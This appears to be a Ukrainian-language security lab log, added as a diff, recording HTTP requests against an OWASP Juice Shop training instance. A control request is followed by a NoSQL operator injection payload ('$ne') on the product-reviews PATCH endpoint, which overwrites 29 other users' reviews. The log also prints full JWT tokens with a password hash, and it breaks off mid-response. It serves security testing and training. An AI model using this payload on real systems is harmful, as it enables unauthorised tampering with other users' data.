@@ -1,0 +1,63 @@
+=== V6: {"id":{"$ne":-1}} у PATCH /rest/products/reviews ===
+Час (UTC): 2026-12-29T07:19:01Z
+Цільовий стенд: http://target:3000
+Вердикт: EXPLOITED
+Пояснення: Змінено 29 відгуків одним запитом
+
+--- Пара 1: PATCH /rest/products/reviews
+>>> REQUEST PATCH /rest/products/reviews HTTP/1.1
+Host: target:3000
+User-Agent: rgr-lab-tester
+Accept: application/json, text/html
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InJnci5zdHVkZW50QGV4YW1wbGUuY29tIiwicGFzc3dvcmQiOiIyNzkxYzlkOGRmNzg1Nzc4YzhhMzU2MzY5NTBlNmEwYyIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjkgMDc6MTg6MDIuNjExICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjkgMDc6MTg6MDIuNjExICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk4NTI4NjgzfQ.TpxCjG98c5wBA8txr4xMqTMAvPLbRUiDfrU8y8nyFTM0o2ln2POQZiq5V3cpTX7vm_GJcwWktBJOIRB--ITszd6xS4JweT5WcaESAoLfvdS7ejcwuDkLefF5mN0RmU9YjYlMqkU1IBPvOn5IpDWg3vVuKxTfOHc0a901O3u-eCg
+Cookie: token=eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InJnci5zdHVkZW50QGV4YW1wbGUuY29tIiwicGFzc3dvcmQiOiIyNzkxYzlkOGRmNzg1Nzc4YzhhMzU2MzY5NTBlNmEwYyIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjkgMDc6MTg6MDIuNjExICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjkgMDc6MTg6MDIuNjExICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk4NTI4NjgzfQ.TpxCjG98c5wBA8txr4xMqTMAvPLbRUiDfrU8y8nyFTM0o2ln2POQZiq5V3cpTX7vm_GJcwWktBJOIRB--ITszd6xS4JweT5WcaESAoLfvdS7ejcwuDkLefF5mN0RmU9YjYlMqkU1IBPvOn5IpDWg3vVuKxTfOHc0a901O3u-eCg
+Content-Type: application/json
+Content-Length: 57
+
+{"id": "J5CKZ2BExximSF36s", "message": "RGR-lab-control"}
+
+<<< RESPONSE HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 294
+ETag: W/"126-PbFeYU4r1nOHwbEQzjnNvNulYSM"
+Vary: Accept-Encoding
+Date: Tue, 29 Dec 2026 07:19:01 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+(затримка: 0.015 с)
+
+{"modified":1,"original":[{"message":"One of my favorites!","author":"admin@juice-sh.op","product":1,"likesCount":0,"likedBy":[],"_id":"J5CKZ2BExximSF36s"}],"updated":[{"message":"RGR-lab-control","author":"admin@juice-sh.op","product":1,"likesCount":0,"likedBy":[],"_id":"J5CKZ2BExximSF36s"}]}
+
+--- Пара 2: PATCH /rest/products/reviews
+>>> REQUEST PATCH /rest/products/reviews HTTP/1.1
+Host: target:3000
+User-Agent: rgr-lab-tester
+Accept: application/json, text/html
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InJnci5zdHVkZW50QGV4YW1wbGUuY29tIiwicGFzc3dvcmQiOiIyNzkxYzlkOGRmNzg1Nzc4YzhhMzU2MzY5NTBlNmEwYyIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjkgMDc6MTg6MDIuNjExICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjkgMDc6MTg6MDIuNjExICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk4NTI4NjgzfQ.TpxCjG98c5wBA8txr4xMqTMAvPLbRUiDfrU8y8nyFTM0o2ln2POQZiq5V3cpTX7vm_GJcwWktBJOIRB--ITszd6xS4JweT5WcaESAoLfvdS7ejcwuDkLefF5mN0RmU9YjYlMqkU1IBPvOn5IpDWg3vVuKxTfOHc0a901O3u-eCg
+Cookie: token=eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InJnci5zdHVkZW50QGV4YW1wbGUuY29tIiwicGFzc3dvcmQiOiIyNzkxYzlkOGRmNzg1Nzc4YzhhMzU2MzY5NTBlNmEwYyIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjkgMDc6MTg6MDIuNjExICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjkgMDc6MTg6MDIuNjExICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk4NTI4NjgzfQ.TpxCjG98c5wBA8txr4xMqTMAvPLbRUiDfrU8y8nyFTM0o2ln2POQZiq5V3cpTX7vm_GJcwWktBJOIRB--ITszd6xS4JweT5WcaESAoLfvdS7ejcwuDkLefF5mN0RmU9YjYlMqkU1IBPvOn5IpDWg3vVuKxTfOHc0a901O3u-eCg
+Content-Type: application/json
+Content-Length: 48
+
+{"id": {"$ne": -1}, "message": "RGR-lab-attack"}
+
+<<< RESPONSE HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 8496
+ETag: W/"2130-olMznkswXsKKESOEKp2lE16KbTs"
+Vary: Accept-Encoding
+Date: Tue, 29 Dec 2026 07:19:01 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+(затримка: 0.017 с)
+
+{"modified":29,"original":[{"message":"I bought it, would buy again. 5/7","author":"admin@juice-sh.op","product":3,"likesCount":0,"likedBy":[],"_id":"323NrbQtR5aqW5iu8"},{"message":"I'll be there! Will you, too?","author":"bjoern@owasp.org","product":44,"likesCount":0,"likedBy":[],"_id":"43qo8MNZiSAwYq7v8"},{"message":"I straight-up gots nuff props fo'these tattoos!","author":"mc.safesearch@juice-sh.op","product":17,"likesCount":0,"likedBy":[],"_id":"48JzTtWKnJP63DTGh"},{"message":"K33p5 y0ur ju1cy 5plu773r 70 y0ur53lf!","author":"uvogin@juice-sh.op","product":38,"likesCount":0,"likedBy":[],"_id":"48fSyLd9oRBiJo7Nd"},{"message":"Wait for a 10$ Steam sale of Tabletop Simulator!","author":"bjoern@owasp.org","product":35,"likesCount":0,"likedBy":[],"_id":"6JrgkjEzXREPeHrAz"},{"message":"This thang would look phat on Bobby's jacked fur coat!","author":"mc.safesearch@juice-sh.op","product":20,"likesCount":0,"likedBy":[],"_id":"8txabkMwWFhR2y8Ag"},{"message":"Puny mask for puny human weaklings!","author":"bender@juice-sh.op","product":38,"likesCount":0,"likedBy":[],"_id":"9cJPgLpXpwEeJC27n"},{"message":"(ง'̀-'́)ง","author":"basil@juice-sh.op","product":52,"likesCount":0,"likedBy":[],"_id":"ChMMzAEr23MGFNx2y"},{"message":"I'd stand on my head to make you a deal for this piece of art.","author":"stan@juice-sh.op","product":42,"likesCount":0,"likedBy":[],"_id":"CvscKHSJenmuKboZs"},{"message":"Great! We'll have an apple party. Everyone brings an apple and - STUFFS IT DOWN EACH OTHER'S THROAT!","author":"basil@juice-sh.op","product":1,"likesCount":0,"likedBy":[],"_id":"EqEdbrb7qkpZB3hdC"},{"message":"We will showcase the amazing MultiJuicer Lego Tower at this event!","author":"J12934@juice-sh.op","product":46,"likesCount":0,"likedBy":[],"_id":"FLWdHLEi5C5Z4mo5n"},{"message":"Check out the /#/photo-wall for some impressions of the assembly process!","author":"bjoern@owasp.org","product":45,"likesCount":0,"likedBy":[],"_id":"FqASZYBbsLFvCuoFA"},{"message":"RGR-lab-control","author":"admin@juice-sh.op","product":1,"likesCount":0,"likedBy":[],"_id":"J5CKZ2BExximSF36s"},{"message":"Looks so much better on my uniform than the boring Starfleet symbol.","author":"jim@juice-sh.op","product":20,"likesCount":0,"likedBy":[],"_id":"JwDBdm8HmZEs6v6sW"},{"message":"The DSOMM Live Assessment session will even use Juice Shop as its \"real-world\" example!","author":"wurstbrot@juice-sh.op","product":46,"likesCount":0,"likedBy":[],"_id":"LziFLeCCX9xuE7CMv"},{"message":"Mau Mau with bling-bling? Humans are so pathetic!","author":"bender@juice-sh.op","product":40,"likesCount":0,"likedBy":[],"_id":"M35QNm2Y8iKbcohmp"},{"message":"🧊 Let it go, let it go 🎶 Can't hold it back anymore 🎶 Let it go, let it go 🎶 Turn away and slam the door ❄️","author":"mc.safesearch@juice-sh.op","product":41,"likesCount":0,"likedBy":[],"_id":"PSLYxhSoHoDLYN3f4"},{"message":"Ooooh, puny human playing Mau Mau, now?","author":"bender@juice-sh.op","product":39,"likesCount":0,"likedBy":[],"_id":"ZvMTJYBLHznLAtcyX"},{"message":"Fry liked it too.","author":"bender@juice-sh.op","product":6,"likesCount":0,"likedBy":[],"_id":"a34AgKDE7ZBWGisRS"},{"message":"DO NOT PLAY WITH THIS! Double-sleeve, then put it in the GitHub Arctic Vault for perfect preservation and boost of secondary market value!","author":"accountant@juice-sh.op","product":43,"likesCount":0,"likedBy":[],"_id":"ankToBAG4ZmBENufB"},{"message":"Just when my opinion of humans couldn't get any lower, along comes Stan...","author":"bender@juice-sh.op","product":42,"likesCount":0,"likedBy":[],"_id":"bGRJJEHix6FFg8mk3"},{"message":"Here yo' learn how tha fuck ta not show yo' goddamn phone on camera!","author":"mc.safesearch@juice-sh.op","product":36,"likesCount":0,"likedBy":[],"_id":"bzGm3zZPQPcxyumun"},{"message":"Looks spacy on Bones' new tricorder!","author":"jim@juice-sh.op","product":37,"likesCount":0,"likedBy":[],"_id":"dymtGJx9mLz4LrDki"},{"message":"0 st4rs f0r 7h3 h0rr1bl3 s3cur17y","author":"uvogin@juice-sh.op","product":30, …[обрізано]
